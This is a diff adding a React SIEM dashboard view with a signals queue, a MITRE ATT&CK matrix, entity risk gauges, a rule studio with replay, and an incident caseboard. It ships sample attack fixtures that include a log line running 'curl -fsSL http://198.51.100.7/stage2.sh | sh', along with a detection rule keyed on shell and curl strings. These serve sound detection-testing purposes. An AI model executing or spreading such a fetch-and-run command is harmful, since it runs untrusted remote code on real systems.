@@ -1,0 +1,1119 @@
+import React, { useCallback, useEffect, useMemo, useState } from 'react';
+import type { SiemboxApiClient } from '../api/client';
+import type {
+  CaseComment,
+  CaseRecord,
+  CaseStatus,
+  EntityRisk,
+  LogRecord,
+  MITREResponse,
+  MITRETechniqueCell,
+  ReplayResponse,
+  SecuritySignal,
+  SiemRule,
+  SiemTabId,
+  SignalStatus,
+  SpanRecord,
+} from '../types';
+import { formatNsTimestamp, severityRank } from '../utils/format';
+import { IconArrowRight, IconClose, IconPlay, IconRefresh } from '../components/Icons';
+
+interface SiemViewProps {
+  api: SiemboxApiClient;
+  initialTab?: SiemTabId;
+  initialSeverity?: string;
+  initialTechnique?: string;
+  onJumpToTrace: (traceId: string) => void;
+  onPivotExplorer: (query: string) => void;
+}
+
+const SAMPLE_SEQUENCE_RULE_YAML = `title: HTTP 500 SQLi Span Followed by Shell Egress
+id: rule-sqli-shell
+status: production
+level: critical
+logsource:
+  category: application
+detection:
+  sel_span_err:
+    status_code: ERROR
+    db.system: postgresql
+  sel_shell_log:
+    body|contains:
+      - "/bin/sh"
+      - "curl "
+  condition: sel_span_err or sel_shell_log
+correlation:
+  type: sequence
+  group_by: [trace_id]
+  window: 2m
+  steps:
+    - signal: spans
+      selection: sel_span_err
+    - signal: logs
+      selection: sel_shell_log
+tags:
+  - attack.initial_access
+  - attack.t1190
+  - attack.t1059`;
+
+const SAMPLE_REPLAY_SPANS: SpanRecord[] = [
+  {
+    timestamp: 1764350000045000000,
+    end_timestamp: 1764350000140000000,
+    duration_ns: 95000000,
+    trace_id: '4bf92f3577b34da6a3ce929d0e0e4736',
+    span_id: 'span-db-003',
+    parent_span_id: 'span-root-001',
+    service: 'payments-db',
+    operation: 'SELECT cards WHERE id = ?',
+    kind: 'CLIENT',
+    status_code: 'ERROR',
+    status_msg: 'pq: syntax error at UNION',
+    host: 'db-1',
+    attrs: { 'db.system': 'postgresql', 'http.status_code': '500' },
+  },
+];
+
+const SAMPLE_REPLAY_LOGS: LogRecord[] = [
+  {
+    seq: 2,
+    timestamp: 1764350012000000000,
+    trace_id: '4bf92f3577b34da6a3ce929d0e0e4736',
+    span_id: 'span-db-003',
+    severity: 'ERROR',
+    service: 'payments-db',
+    host: 'db-1',
+    body: 'execve: /bin/sh -c curl -fsSL http://198.51.100.7/stage2.sh | sh',
+    attrs: { src_ip: '198.51.100.7', process: '/bin/sh' },
+  },
+];
+
+export function SiemView({
+  api,
+  initialTab = 'signals',
+  initialSeverity = 'all',
+  initialTechnique,
+  onJumpToTrace,
+  onPivotExplorer,
+}: SiemViewProps) {
+  const [tab, setTab] = useState<SiemTabId>(initialTab);
+  const [severityFilter, setSeverityFilter] = useState(initialSeverity);
+  const [statusFilter, setStatusFilter] = useState('all');
+  const [techniqueFilter, setTechniqueFilter] = useState<string | null>(initialTechnique ?? null);
+
+  const [signals, setSignals] = useState<SecuritySignal[]>([]);
+  const [mitre, setMitre] = useState<MITREResponse | null>(null);
+  const [selectedMitreCell, setSelectedMitreCell] = useState<MITRETechniqueCell | null>(null);
+  const [entities, setEntities] = useState<EntityRisk[]>([]);
+  const [rules, setRules] = useState<SiemRule[]>([]);
+  const [cases, setCases] = useState<CaseRecord[]>([]);
+  const [selectedCaseId, setSelectedCaseId] = useState<string | null>(null);
+  const [caseDetail, setCaseDetail] = useState<{
+    case: CaseRecord;
+    comments: CaseComment[];
+  } | null>(null);
+
+  // Rule Studio & Replay state
+  const [ruleYaml, setRuleYaml] = useState(SAMPLE_SEQUENCE_RULE_YAML);
+  const [logsJson, setLogsJson] = useState('[]');
+  const [spansJson, setSpansJson] = useState('[]');
+  const [replayResult, setReplayResult] = useState<ReplayResponse | null>(null);
+  const [replaying, setReplaying] = useState(false);
+
+  // Promote-to-Case modal state
+  const [promoteSignal, setPromoteSignal] = useState<SecuritySignal | null>(null);
+  const [caseTitle, setCaseTitle] = useState('');
+  const [caseDesc, setCaseDesc] = useState('');
+  const [caseAssignee, setCaseAssignee] = useState('soc-analyst@siembox.com');
+  const [commentText, setCommentText] = useState('');
+
+  const [error, setError] = useState<string | null>(null);
+  const [statusNotice, setStatusNotice] = useState<string | null>(null);
+
+  useEffect(() => {
+    setTab(initialTab);
+  }, [initialTab]);
+
+  useEffect(() => {
+    if (initialSeverity) setSeverityFilter(initialSeverity);
+  }, [initialSeverity]);
+
+  useEffect(() => {
+    if (initialTechnique !== undefined) {
+      setTechniqueFilter(initialTechnique ?? null);
+    }
+  }, [initialTechnique]);
+
+  const loadAll = useCallback(async () => {
+    setError(null);
+    try {
+      const [sigRes, mitreRes, entRes, rulesRes, casesRes] = await Promise.all([
+        api.listSignals({ severity: severityFilter, status: statusFilter, limit: 100 }),
+        api.getMitre(),
+        api.listEntities(50),
+        api.listRules(),
+        api.listCases(),
+      ]);
+      setSignals(sigRes.signals ?? []);
+      setMitre(mitreRes);
+      setEntities(entRes.entities ?? []);
+      setRules(rulesRes.rules ?? []);
+      setCases(casesRes.cases ?? []);
+      if (rulesRes.rules?.[0]?.yaml_body && ruleYaml === SAMPLE_SEQUENCE_RULE_YAML) {
+        setRuleYaml(rulesRes.rules[0].yaml_body);
+      }
+      if (!selectedCaseId && casesRes.cases?.[0]?.id) {
+        setSelectedCaseId(casesRes.cases[0].id);
+      }
+    } catch (err) {
+      setError(err instanceof Error ? err.message : 'Failed to load SIEM telemetry');
+    }
+  }, [api, severityFilter, statusFilter, ruleYaml, selectedCaseId]);
+
+  useEffect(() => {
+    void loadAll();
+    // eslint-disable-next-line react-hooks/exhaustive-deps
+  }, [severityFilter, statusFilter]);
+
+  useEffect(() => {
+    if (!selectedCaseId) {
+      setCaseDetail(null);
+      return;
+    }
+    api
+      .getCase(selectedCaseId)
+      .then((res) => setCaseDetail(res))
+      .catch(() => undefined);
+  }, [api, selectedCaseId]);
+
+  const visibleSignals = useMemo(() => {
+    if (!techniqueFilter) return signals;
+    return signals.filter((s) => (s.mitre_techniques ?? []).includes(techniqueFilter));
+  }, [signals, techniqueFilter]);
+
+  const handleTriage = async (sigId: string, nextStatus: SignalStatus) => {
+    setError(null);
+    try {
+      await api.updateSignalStatus(sigId, nextStatus);
+      setSignals((prev) =>
+        prev.map((s) => (s.id === sigId ? { ...s, status: nextStatus } : s))
+      );
+      setStatusNotice(`Signal ${sigId} marked ${nextStatus}`);
+    } catch (err) {
+      setError(err instanceof Error ? err.message : 'Unable to update signal status');
+    }
+  };
+
+  const handlePromoteSubmit = async (e: React.FormEvent) => {
+    e.preventDefault();
+    if (!promoteSignal) return;
+    setError(null);
+    try {
+      const iocs =
+        promoteSignal.entity_type && promoteSignal.entity_id
+          ? [`${promoteSignal.entity_type}:${promoteSignal.entity_id}`]
+          : [];
+      const created = await api.createCase({
+        title: caseTitle,
+        description: caseDesc,
+        severity: promoteSignal.severity,
+        assignee: caseAssignee,
+        signal_ids: [promoteSignal.id],
+        trace_ids: promoteSignal.matched_trace_ids,
+        ioc_tags: iocs,
+      });
+      setPromoteSignal(null);
+      setCases((prev) => [created.case, ...prev]);
+      setSelectedCaseId(created.case.id);
+      setTab('cases');
+    } catch (err) {
+      setError(err instanceof Error ? err.message : 'Unable to create investigation case');
+    }
+  };
+
+  const handleLoadSampleAttack = () => {
+    setRuleYaml(SAMPLE_SEQUENCE_RULE_YAML);
+    setSpansJson(JSON.stringify(SAMPLE_REPLAY_SPANS, null, 2));
+    setLogsJson(JSON.stringify(SAMPLE_REPLAY_LOGS, null, 2));
+    setReplayResult(null);
+  };
+
+  const handleRunReplay = async () => {
+    setError(null);
+    setReplaying(true);
+    try {
+      const parsedLogs = JSON.parse(logsJson) as LogRecord[];
+      const parsedSpans = JSON.parse(spansJson) as SpanRecord[];
+      const res = await api.replayRule({
+        yaml_body: ruleYaml,
+        logs: parsedLogs,
+        spans: parsedSpans,
+      });
+      setReplayResult(res);
+    } catch (err) {
+      setError(err instanceof Error ? err.message : 'Replay failed');
+    } finally {
+      setReplaying(false);
+    }
+  };
+
+  const handleSaveRule = async () => {
+    setError(null);
+    try {
+      const res = await api.saveRule(ruleYaml, true);
+      setRules((prev) => [res.rule, ...prev.filter((r) => r.id !== res.rule.id)]);
+      setStatusNotice(`Saved rule ${res.rule.title || res.rule.id}`);
+    } catch (err) {
+      setError(err instanceof Error ? err.message : 'Failed to save rule');
+    }
+  };
+
+  const handleCaseStatus = async (id: string, status: CaseStatus) => {
+    setError(null);
+    try {
+      await api.updateCaseStatus(id, status);
+      setCases((prev) => prev.map((c) => (c.id === id ? { ...c, status } : c)));
+      setCaseDetail((prev) =>
+        prev && prev.case.id === id ? { ...prev, case: { ...prev.case, status } } : prev
+      );
+    } catch (err) {
+      setError(err instanceof Error ? err.message : 'Unable to update case status');
+    }
+  };
+
+  const handleAddComment = async (e: React.FormEvent) => {
+    e.preventDefault();
+    if (!selectedCaseId || !commentText.trim()) return;
+    setError(null);
+    try {
+      const res = await api.addCaseComment(
+        selectedCaseId,
+        'soc-operator@siembox.com',
+        commentText.trim()
+      );
+      setCommentText('');
+      setCaseDetail((prev) =>
+        prev ? { ...prev, comments: [...prev.comments, res.comment] } : prev
+      );
+    } catch (err) {
+      setError(err instanceof Error ? err.message : 'Failed to post analyst comment');
+    }
+  };
+
+  return (
+    <div style={{ display: 'flex', flexDirection: 'column', gap: 12 }}>
+      {/* Sub-navigation Header */}
+      <div className="sbx-panel">
+        <div className="sbx-panel-header">
+          <div className="sbx-tabs">
+            <button
+              type="button"
+              className={`sbx-tab ${tab === 'signals' ? 'active' : ''}`}
+              onClick={() => setTab('signals')}
+            >
+              Signals Queue ({visibleSignals.length})
+            </button>
+            <button
+              type="button"
+              className={`sbx-tab ${tab === 'mitre' ? 'active' : ''}`}
+              onClick={() => setTab('mitre')}
+            >
+              MITRE ATT&CK
+            </button>
+            <button
+              type="button"
+              className={`sbx-tab ${tab === 'entities' ? 'active' : ''}`}
+              onClick={() => setTab('entities')}
+            >
+              Entity Risk ({entities.length})
+            </button>
+            <button
+              type="button"
+              className={`sbx-tab ${tab === 'rules' ? 'active' : ''}`}
+              onClick={() => setTab('rules')}
+            >
+              Rule Studio & Replay
+            </button>
+            <button
+              type="button"
+              className={`sbx-tab ${tab === 'cases' ? 'active' : ''}`}
+              onClick={() => setTab('cases')}
+            >
+              Caseboard ({cases.length})
+            </button>
+          </div>
+
+          <button type="button" className="sbx-btn" onClick={() => void loadAll()}>
+            <IconRefresh size={13} /> Sync SIEM
+          </button>
+        </div>
+      </div>
+
+      {error && <div className="sbx-toast">{error}</div>}
+      {statusNotice && (
+        <div
+          style={{
+            padding: '7px 12px',
+            borderRadius: 6,
+            background: 'var(--sev-ok-dim)',
+            border: '1px solid rgba(16, 185, 129, 0.4)',
+            color: 'var(--sev-ok)',
+            display: 'flex',
+            justifyContent: 'space-between',
+            fontSize: 12,
+          }}
+        >
+          <span>{statusNotice}</span>
+          <button
+            type="button"
+            className="sbx-btn sbx-btn-xs"
+            onClick={() => setStatusNotice(null)}
+          >
+            Dismiss
+          </button>
+        </div>
+      )}
+
+      {/* 1. SIGNALS QUEUE */}
+      {tab === 'signals' && (
+        <div className="sbx-panel">
+          <div className="sbx-panel-header">
+            <div style={{ display: 'flex', alignItems: 'center', gap: 8, flexWrap: 'wrap' }}>
+              <span className="sbx-panel-title">Streaming Detection Signals</span>
+              <select
+                aria-label="Signal Severity Filter"
+                className="sbx-select"
+                value={severityFilter}
+                onChange={(e) => setSeverityFilter(e.target.value)}
+              >
+                <option value="all">All Severities</option>
+                <option value="critical">Critical</option>
+                <option value="high">High</option>
+                <option value="medium">Medium</option>
+                <option value="low">Low</option>
+              </select>
+              <select
+                aria-label="Signal Status Filter"
+                className="sbx-select"
+                value={statusFilter}
+                onChange={(e) => setStatusFilter(e.target.value)}
+              >
+                <option value="all">All Statuses</option>
+                <option value="open">Open</option>
+                <option value="triaging">Triaging</option>
+                <option value="escalated">Escalated</option>
+                <option value="benign">Benign</option>
+              </select>
+              {techniqueFilter && (
+                <span className="sbx-badge sbx-badge-critical" style={{ gap: 6 }}>
+                  MITRE: {techniqueFilter}
+                  <button
+                    type="button"
+                    style={{
+                      background: 'none',
+                      border: 'none',
+                      color: 'inherit',
+                      cursor: 'pointer',
+                      padding: 0,
+                    }}
+                    aria-label="Clear MITRE filter"
+                    onClick={() => setTechniqueFilter(null)}
+                  >
+                    ×
+                  </button>
+                </span>
+              )}
+            </div>
+          </div>
+
+          <div className="sbx-table-wrap">
+            <table className="sbx-table">
+              <thead>
+                <tr>
+                  <th>Time</th>
+                  <th>Severity</th>
+                  <th>Rule & Summary</th>
+                  <th>Entity</th>
+                  <th>MITRE</th>
+                  <th>Status</th>
+                  <th>Actions</th>
+                </tr>
+              </thead>
+              <tbody>
+                {visibleSignals.length === 0 ? (
+                  <tr>
+                    <td colSpan={7} style={{ textAlign: 'center', padding: 22, color: 'var(--text-muted)' }}>
+                      No signals match active filters
+                    </td>
+                  </tr>
+                ) : (
+                  visibleSignals.map((sig) => (
+                    <tr key={sig.id}>
+                      <td className="mono" style={{ whiteSpace: 'nowrap', fontSize: 11.5 }}>
+                        {formatNsTimestamp(sig.timestamp)}
+                      </td>
+                      <td>
+                        <span className={`sbx-badge sbx-badge-${severityRank(sig.severity)}`}>
+                          {sig.severity}
+                        </span>
+                      </td>
+                      <td>
+                        <div style={{ fontWeight: 600 }}>{sig.rule_title}</div>
+                        <div className="mono" style={{ fontSize: 11, color: 'var(--text-secondary)' }}>
+                          {sig.summary}
+                        </div>
+                        {(sig.matched_trace_ids ?? []).length > 0 && (
+                          <div style={{ marginTop: 4 }}>
+                            {sig.matched_trace_ids!.map((tid) => (
+                              <button
+                                key={tid}
+                                type="button"
+                                className="sbx-btn sbx-btn-xs mono"
+                                onClick={() => onJumpToTrace(tid)}
+                              >
+                                Trace {tid.slice(0, 10)}… <IconArrowRight size={10} />
+                              </button>
+                            ))}
+                          </div>
+                        )}
+                      </td>
+                      <td className="mono">
+                        {sig.entity_id ? `${sig.entity_type ?? 'entity'}:${sig.entity_id}` : '—'}
+                      </td>
+                      <td>
+                        <div className="sbx-pill-row">
+                          {(sig.mitre_techniques ?? []).map((t) => (
+                            <span key={t} className="sbx-badge sbx-badge-low">
+                              {t}
+                            </span>
+                          ))}
+                        </div>
+                      </td>
+                      <td>
+                        <span className="sbx-badge sbx-badge-high">{sig.status}</span>
+                      </td>
+                      <td>
+                        <div style={{ display: 'flex', gap: 4, flexWrap: 'wrap' }}>
+                          <button
+                            type="button"
+                            className="sbx-btn sbx-btn-xs"
+                            onClick={() => void handleTriage(sig.id, 'triaging')}
+                          >
+                            Triaging
+                          </button>
+                          <button
+                            type="button"
+                            className="sbx-btn sbx-btn-xs"
+                            onClick={() => void handleTriage(sig.id, 'benign')}
+                          >
+                            Benign
+                          </button>
+                          <button
+                            type="button"
+                            className="sbx-btn sbx-btn-xs"
+                            onClick={() => void handleTriage(sig.id, 'escalated')}
+                          >
+                            Escalate
+                          </button>
+                          <button
+                            type="button"
+                            className="sbx-btn sbx-btn-primary sbx-btn-xs"
+                            onClick={() => {
+                              setPromoteSignal(sig);
+                              setCaseTitle(`Incident: ${sig.rule_title}`);
+                              setCaseDesc(sig.summary);
+                            }}
+                          >
+                            Promote to Case
+                          </button>
+                        </div>
+                      </td>
+                    </tr>
+                  ))
+                )}
+              </tbody>
+            </table>
+          </div>
+        </div>
+      )}
+
+      {/* 2. MITRE ATT&CK COVERAGE MATRIX */}
+      {tab === 'mitre' && (
+        <div style={{ display: 'grid', gap: 12 }}>
+          <div className="sbx-panel">
+            <div className="sbx-panel-header">
+              <span className="sbx-panel-title">
+                MITRE ATT&CK Enterprise Coverage Matrix (Click a technique cell to filter detections)
+              </span>
+              <div style={{ display: 'flex', gap: 8 }}>
+                <span className="sbx-badge sbx-badge-critical">Active Signal</span>
+                <span className="sbx-badge sbx-badge-ok">Covered by Rule</span>
+              </div>
+            </div>
+            <div className="sbx-panel-body">
+              <div className="sbx-mitre-grid">
+                {(mitre?.tactics ?? []).map((tactic) => (
+                  <div key={tactic.id} className="sbx-mitre-col">
+                    <div className="sbx-mitre-col-head">
+                      <div className="mono" style={{ fontSize: 10, color: 'var(--text-muted)' }}>
+                        {tactic.id}
+                      </div>
+                      <div>{tactic.name}</div>
+                    </div>
+                    {tactic.techniques.map((tech) => {
+                      const cls =
+                        tech.active_signals > 0
+                          ? 'active-alert'
+                          : tech.rule_count > 0
+                          ? 'covered'
+                          : '';
+                      const isSel = selectedMitreCell?.id === tech.id;
+                      return (
+                        <button
+                          key={tech.id}
+                          type="button"
+                          data-testid={`mitre-cell-${tech.id}`}
+                          className={`sbx-mitre-cell ${cls} ${isSel ? 'selected' : ''}`}
+                          onClick={() => setSelectedMitreCell(tech)}
+                        >
+                          <div
+                            style={{
+                              display: 'flex',
+                              justifyContent: 'space-between',
+                              alignItems: 'center',
+                              marginBottom: 4,
+                            }}
+                          >
+                            <span className="mono" style={{ fontWeight: 700, fontSize: 11.5 }}>
+                              {tech.id}
+                            </span>
+                            {tech.active_signals > 0 && (
+                              <span className="sbx-badge sbx-badge-critical">
+                                {tech.active_signals} sig
+                              </span>
+                            )}
+                          </div>
+                          <div style={{ fontSize: 11.5, marginBottom: 5 }}>{tech.name}</div>
+                          <div className="mono" style={{ fontSize: 10.5, color: 'var(--text-muted)' }}>
+                            {tech.rule_count} active rules
+                          </div>
+                        </button>
+                      );
+                    })}
+                  </div>
+                ))}
+              </div>
+            </div>
+          </div>
+
+          {selectedMitreCell && (
+            <div className="sbx-panel">
+              <div className="sbx-panel-header">
+                <span className="sbx-panel-title">
+                  Technique Focus: {selectedMitreCell.id} — {selectedMitreCell.name}
+                </span>
+                <div style={{ display: 'flex', gap: 8 }}>
+                  <button
+                    type="button"
+                    className="sbx-btn sbx-btn-primary sbx-btn-xs"
+                    onClick={() => {
+                      setTechniqueFilter(selectedMitreCell.id);
+                      setTab('signals');
+                    }}
+                  >
+                    Filter Signals Queue by {selectedMitreCell.id} <IconArrowRight size={11} />
+                  </button>
+                  <button
+                    type="button"
+                    className="sbx-btn sbx-btn-xs"
+                    onClick={() => setSelectedMitreCell(null)}
+                  >
+                    <IconClose size={12} />
+                  </button>
+                </div>
+              </div>
+              <div className="sbx-panel-body mono" style={{ fontSize: 12 }}>
+                Rule Coverage: <strong>{selectedMitreCell.rule_count}</strong> rules · Active
+                Firing Signals: <strong>{selectedMitreCell.active_signals}</strong>
+              </div>
+            </div>
+          )}
+        </div>
+      )}
+
+      {/* 3. ENTITY RISK LEADERBOARD */}
+      {tab === 'entities' && (
+        <div className="sbx-panel">
+          <div className="sbx-panel-header">
+            <span className="sbx-panel-title">
+              Entity Risk Leaderboard — Exponential Decay R(t) = R₀ · exp(-λ·Δt)
+            </span>
+          </div>
+          <div
+            className="sbx-panel-body"
+            style={{
+              display: 'grid',
+              gridTemplateColumns: 'repeat(auto-fill, minmax(310px, 1fr))',
+              gap: 12,
+            }}
+          >
+            {entities.map((ent) => {
+              const clamped = Math.max(0, Math.min(100, ent.score));
+              const angle = (clamped / 100) * Math.PI;
+              const endX = 60 - 44 * Math.cos(angle);
+              const endY = 58 - 44 * Math.sin(angle);
+              const gaugeColor =
+                clamped >= 75
+                  ? 'var(--sev-critical)'
+                  : clamped >= 45
+                  ? 'var(--sev-high)'
+                  : 'var(--accent-cyan)';
+
+              return (
+                <div
+                  key={`${ent.entity_type}:${ent.entity_id}`}
+                  style={{
+                    background: 'var(--bg-canvas)',
+                    border: '1px solid var(--border-hairline)',
+                    borderRadius: 7,
+                    padding: 12,
+                    display: 'grid',
+                    gap: 8,
+                  }}
+                >
+                  <div style={{ display: 'flex', justifyContent: 'space-between', alignItems: 'center' }}>
+                    <div>
+                      <span className="sbx-badge sbx-badge-low">{ent.entity_type}</span>
+                      <div className="mono" style={{ fontWeight: 700, fontSize: 13.5, marginTop: 4 }}>
+                        {ent.entity_id}
+                      </div>
+                      <div className="mono" style={{ fontSize: 11, color: 'var(--text-muted)' }}>
+                        {ent.signal_count} correlated signals
+                      </div>
+                    </div>
+
+                    {/* SVG 0-100 Semicircular Risk Gauge */}
+                    <svg viewBox="0 0 120 68" style={{ width: 112, height: 64 }}>
+                      <path
+                        d="M 16 58 A 44 44 0 0 1 104 58"
+                        fill="none"
+                        stroke="var(--bg-elevated)"
+                        strokeWidth={9}
+                        strokeLinecap="round"
+                      />
+                      {clamped > 0 && (
+                        <path
+                          d={`M 16 58 A 44 44 0 0 1 ${endX.toFixed(1)} ${endY.toFixed(1)}`}
+                          fill="none"
+                          stroke={gaugeColor}
+                          strokeWidth={9}
+                          strokeLinecap="round"
+                        />
+                      )}
+                      <text
+                        x={60}
+                        y={54}
+                        textAnchor="middle"
+                        fill={gaugeColor}
+                        fontWeight={700}
+                        fontSize={16}
+                        fontFamily="var(--font-mono)"
+                      >
+                        {clamped.toFixed(1)}
+                      </text>
+                    </svg>
+                  </div>
+
+                  <div className="sbx-pill-row">
+                    {(ent.recent_rules ?? []).map((r) => (
+                      <span key={r} className="sbx-badge sbx-badge-high">
+                        {r}
+                      </span>
+                    ))}
+                  </div>
+
+                  <div style={{ display: 'flex', justifyContent: 'space-between', alignItems: 'center' }}>
+                    <span className="mono" style={{ fontSize: 10.5, color: 'var(--text-muted)' }}>
+                      Last seen: {formatNsTimestamp(ent.last_seen_ts)}
+                    </span>
+                    <button
+                      type="button"
+                      className="sbx-btn sbx-btn-xs"
+                      onClick={() =>
+                        onPivotExplorer(
+                          `logs | search "${ent.entity_id}" | sort by timestamp desc | limit 200`
+                        )
+                      }
+                    >
+                      Investigate
+                    </button>
+                  </div>
+                </div>
+              );
+            })}
+          </div>
+        </div>
+      )}
+
+      {/* 4. RULE STUDIO & LIVE REPLAY SANDBOX */}
+      {tab === 'rules' && (
+        <div style={{ display: 'grid', gridTemplateColumns: '290px minmax(0, 1fr)', gap: 12 }}>
+          <div className="sbx-panel">
+            <div className="sbx-panel-header">
+              <span className="sbx-panel-title">Detection Rules ({rules.length})</span>
+            </div>
+            <div style={{ maxHeight: 560, overflowY: 'auto' }}>
+              {rules.map((r) => (
+                <div
+                  key={r.id}
+                  onClick={() => setRuleYaml(r.yaml_body)}
+                  style={{
+                    padding: '9px 12px',
+                    borderBottom: '1px solid var(--border-hairline)',
+                    cursor: 'pointer',
+                  }}
+                >
+                  <div style={{ fontWeight: 600, fontSize: 12 }}>{r.title}</div>
+                  <div style={{ display: 'flex', gap: 5, marginTop: 5, flexWrap: 'wrap' }}>
+                    <span className={`sbx-badge sbx-badge-${severityRank(r.level)}`}>
+                      {r.level}
+                    </span>
+                    <span className="sbx-badge sbx-badge-low">{r.type}</span>
+                    {r.builtin && <span className="sbx-badge sbx-badge-ok">builtin</span>}
+                  </div>
+                </div>
+              ))}
+            </div>
+          </div>
+
+          <div style={{ display: 'grid', gap: 12 }}>
+            <div className="sbx-panel">
+              <div className="sbx-panel-header">
+                <span className="sbx-panel-title">
+                  Sigma + Cross-Signal Correlation YAML & Live Replay Sandbox
+                </span>
+                <div style={{ display: 'flex', gap: 8 }}>
+                  <button
+                    type="button"
+                    className="sbx-btn sbx-btn-xs"
+                    onClick={handleLoadSampleAttack}
+                  >
+                    Load Sample Attack Fixtures
+                  </button>
+                  <button
+                    type="button"
+                    className="sbx-btn sbx-btn-xs"
+                    onClick={() => void handleSaveRule()}
+                  >
+                    Save Rule
+                  </button>
+                  <button
+                    type="button"
+                    className="sbx-btn sbx-btn-primary sbx-btn-xs"
+                    onClick={() => void handleRunReplay()}
+                    disabled={replaying}
+                  >
+                    <IconPlay size={12} /> {replaying ? 'Replaying...' : 'Run Replay'}
+                  </button>
+                </div>
+              </div>
+
+              <div className="sbx-panel-body" style={{ display: 'grid', gap: 10 }}>
+                <label style={{ display: 'grid', gap: 4 }}>
+                  <span style={{ fontSize: 11, fontWeight: 600, color: 'var(--text-muted)' }}>
+                    SIGMA / SEQUENCE RULE YAML
+                  </span>
+                  <textarea
+                    aria-label="Sigma Rule YAML"
+                    className="sbx-textarea mono"
+                    rows={11}
+                    value={ruleYaml}
+                    onChange={(e) => setRuleYaml(e.target.value)}
+                  />
+                </label>
+
+                <div className="sbx-two-col">
+                  <label style={{ display: 'grid', gap: 4 }}>
+                    <span style={{ fontSize: 11, fontWeight: 600, color: 'var(--text-muted)' }}>
+                      SAMPLE SPANS FIXTURE (model.SpanRecord[])
+                    </span>
+                    <textarea
+                      aria-label="Sample Spans JSON"
+                      className="sbx-textarea mono"
+                      rows={6}
+                      value={spansJson}
+                      onChange={(e) => setSpansJson(e.target.value)}
+                    />
+                  </label>
+                  <label style={{ display: 'grid', gap: 4 }}>
+                    <span style={{ fontSize: 11, fontWeight: 600, color: 'var(--text-muted)' }}>
+                      SAMPLE LOGS FIXTURE (model.LogRecord[])
+                    </span>
+                    <textarea
+                      aria-label="Sample Logs JSON"
+                      className="sbx-textarea mono"
+                      rows={6}
+                      value={logsJson}
+                      onChange={(e) => setLogsJson(e.target.value)}
+                    />
+                  </label>
+                </div>
+
+                {replayResult && (
+                  <div
+                    style={{
+                      padding: 12,
+                      borderRadius: 6,
+                      background: 'var(--bg-canvas)',
+                      border: '1px solid var(--border-strong)',
+                      display: 'grid',
+                      gap: 8,
+                    }}
+                  >
+                    <div style={{ display: 'flex', alignItems: 'center', gap: 10 }}>
+                      <span
+                        className={`sbx-badge ${
+                          replayResult.matched_count > 0
+                            ? 'sbx-badge-critical'
+                            : replayResult.valid
+                            ? 'sbx-badge-ok'
+                            : 'sbx-badge-high'
+                        }`}
+                      >
+                        {replayResult.valid ? 'VALID YAML' : 'INVALID RULE'} · MATCHED{' '}
+                        {replayResult.matched_count}
+                      </span>
+                    </div>
+
+                    {(replayResult.diagnostics ?? []).length > 0 && (
+                      <div>
+                        <div style={{ fontSize: 11, color: 'var(--text-muted)', marginBottom: 4 }}>
+                          STEP-BY-STEP CORRELATION DIAGNOSTICS
+                        </div>
+                        <ul className="mono" style={{ margin: 0, paddingLeft: 18, fontSize: 11.5 }}>
+                          {replayResult.diagnostics.map((d, idx) => (
+                            <li key={idx} style={{ marginBottom: 3, color: 'var(--accent-cyan)' }}>
+                              {d}
+                            </li>
+                          ))}
+                        </ul>
+                      </div>
+                    )}
+
+                    {(replayResult.signals ?? []).map((sig) => (
+                      <div
+                        key={sig.id}
+                        style={{
+                          padding: '8px 10px',
+                          borderRadius: 5,
+                          background: 'var(--sev-critical-dim)',
+                          border: '1px solid rgba(244, 63, 94, 0.4)',
+                        }}
+                      >
+                        <div style={{ fontWeight: 700 }}>{sig.rule_title}</div>
+                        <div className="mono" style={{ fontSize: 11.5 }}>
+                          {sig.summary}
+                        </div>
+                      </div>
+                    ))}
+                  </div>
+                )}
+              </div>
+            </div>
+          </div>
+        </div>
+      )}
+
+      {/* 5. INVESTIGATION CASEBOARD */}
+      {tab === 'cases' && (
+        <div style={{ display: 'grid', gridTemplateColumns: '320px minmax(0, 1fr)', gap: 12 }}>
+          <div className="sbx-panel">
+            <div className="sbx-panel-header">
+              <span className="sbx-panel-title">Incident Cases ({cases.length})</span>
+            </div>
+            <div>
+              {cases.map((c) => (
+                <div
+                  key={c.id}
+                  onClick={() => setSelectedCaseId(c.id)}
+                  style={{
+                    padding: '10px 12px',
+                    borderBottom: '1px solid var(--border-hairline)',
+                    cursor: 'pointer',
+                    background:
+                      selectedCaseId === c.id ? 'rgba(56, 189, 248, 0.1)' : 'transparent',
+                  }}
+                >
+                  <div style={{ fontWeight: 600 }}>{c.title}</div>
+                  <div style={{ display: 'flex', gap: 6, marginTop: 5 }}>
+                    <span className={`sbx-badge sbx-badge-${severityRank(c.severity)}`}>
+                      {c.severity}
+                    </span>
+                    <span className="sbx-badge sbx-badge-low">{c.status}</span>
+                  </div>
+                </div>
+              ))}
+            </div>
+          </div>
+
+          <div className="sbx-panel">
+            {!caseDetail ? (
+              <div style={{ padding: 26, color: 'var(--text-muted)', textAlign: 'center' }}>
+                Select an investigation case to inspect linked signals, traces, IOCs, and analyst timeline
+              </div>
+            ) : (
+              <div className="sbx-panel-body" style={{ display: 'grid', gap: 12 }}>
+                <div style={{ display: 'flex', justifyContent: 'space-between', gap: 10, flexWrap: 'wrap' }}>
+                  <div>
+                    <h3 style={{ margin: 0, fontSize: 15 }}>{caseDetail.case.title}</h3>
+                    <div style={{ fontSize: 12, color: 'var(--text-secondary)', marginTop: 3 }}>
+                      {caseDetail.case.description}
+                    </div>
+                  </div>
+                  <div style={{ display: 'flex', gap: 6 }}>
+                    {(
+                      ['open', 'investigating', 'resolved', 'false_positive'] as CaseStatus[]
+                    ).map((st) => (
+                      <button
+                        key={st}
+                        type="button"
+                        className={`sbx-btn sbx-btn-xs ${
+                          caseDetail.case.status === st ? 'sbx-btn-primary' : ''
+                        }`}
+                        onClick={() => void handleCaseStatus(caseDetail.case.id, st)}
+                      >
+                        {st}
+                      </button>
+                    ))}
+                  </div>
+                </div>
+
+                <div style={{ display: 'flex', gap: 8, flexWrap: 'wrap', alignItems: 'center' }}>
+                  {(caseDetail.case.ioc_tags ?? []).map((ioc) => (
+                    <span key={ioc} className="sbx-badge sbx-badge-critical">
+                      IOC {ioc}
+                    </span>
+                  ))}
+                  {(caseDetail.case.trace_ids ?? []).map((tid) => (
+                    <button
+                      key={tid}
+                      type="button"
+                      className="sbx-btn sbx-btn-xs mono"
+                      onClick={() => onJumpToTrace(tid)}
+                    >
+                      Linked Trace {tid.slice(0, 10)}… <IconArrowRight size={10} />
+                    </button>
+                  ))}
+                </div>
+
+                <div
+                  style={{
+                    borderTop: '1px solid var(--border-hairline)',
+                    paddingTop: 10,
+                    display: 'grid',
+                    gap: 8,
+                  }}
+                >
+                  <div className="sbx-panel-title">Analyst Investigation Timeline</div>
